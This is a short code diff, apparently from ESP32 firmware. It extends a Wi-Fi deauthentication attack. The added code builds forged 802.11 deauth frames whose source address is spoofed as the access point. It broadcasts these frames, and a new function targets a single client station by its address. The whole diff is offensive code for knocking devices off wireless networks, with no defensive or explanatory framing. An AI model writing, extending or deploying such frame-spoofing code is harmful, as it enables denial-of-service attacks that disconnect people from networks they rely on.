@@ -25,6 +25,16 @@ void deauthSendRawFrame(const uint8_t *frame_buffer, int size) {
 void deauthSendFrame(const uint8_t* bssid, int chan) {
 	esp_wifi_set_channel(chan, WIFI_SECOND_CHAN_NONE);
 	delay(50);
+	memset(&deauth_frame[4], 0xff, 6); // Addr1: broadcast
+	memcpy(&deauth_frame[10], bssid, 6); // Addr2 (source, spoofed as AP)
+	memcpy(&deauth_frame[16], bssid, 6); // Addr3 (BSSID)
+	deauthSendRawFrame(deauth_frame, sizeof(deauth_frame_default));
+}
+
+void deauthSendFrameToClient(const uint8_t* bssid, const uint8_t* client, int chan) {
+	esp_wifi_set_channel(chan, WIFI_SECOND_CHAN_NONE);
+	delay(50);
+	memcpy(&deauth_frame[4], client, 6); // Addr1: targeted station
 	memcpy(&deauth_frame[10], bssid, 6); // Addr2 (source, spoofed as AP)
 	memcpy(&deauth_frame[16], bssid, 6); // Addr3 (BSSID)
 	deauthSendRawFrame(deauth_frame, sizeof(deauth_frame_default));
